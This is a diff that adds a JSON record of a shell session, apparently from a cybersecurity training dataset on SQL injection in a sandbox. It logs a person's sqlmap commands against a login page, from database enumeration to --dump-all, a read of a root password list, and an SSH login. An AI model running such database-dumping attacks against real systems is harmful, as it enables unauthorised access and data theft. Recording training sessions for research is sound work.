@@ -1,0 +1,110 @@
+{
+ "session_id": "svabensky-SQL_injection_sandbox-117-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1610617085.222,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "python2 sqlmap -u \"server/login.php\"",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "sqlmap -u \"server/login.php\"",
+   "t_start": 108.12600016593933,
+   "t_enter": 108.12600016593933,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "sqlmap -u \"server/login.php\" --forms",
+   "t_start": 148.3230001926422,
+   "t_enter": 148.3230001926422,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "cat /root/pwdlist.txt",
+   "t_start": 216.19200015068054,
+   "t_enter": 216.19200015068054,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "sqlmap -u \"server/login.php\" --forms -dbs",
+   "t_start": 387.01200008392334,
+   "t_enter": 387.01200008392334,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "sqlmap -u \"server/login.php\" --forms --dbs",
+   "t_start": 393.9410002231598,
+   "t_enter": 393.9410002231598,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "sqlmap -u \"server/login.php\" -d app",
+   "t_start": 694.449000120163,
+   "t_enter": 694.449000120163,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "sqlmap -u \"server/login.php\" -D app",
+   "t_start": 718.6290001869202,
+   "t_enter": 718.6290001869202,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "sqlmap -u \"server/login.php\" -D app --forms",
+   "t_start": 735.7130000591278,
+   "t_enter": 735.7130000591278,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "sqlmap -u \"server/login.php\" -D app --forms --dump-all",
+   "t_start": 897.3480000495911,
+   "t_enter": 897.3480000495911,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "ssh harden@server",
+   "t_start": 1208.0270001888275,
+   "t_enter": 1208.0270001888275,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
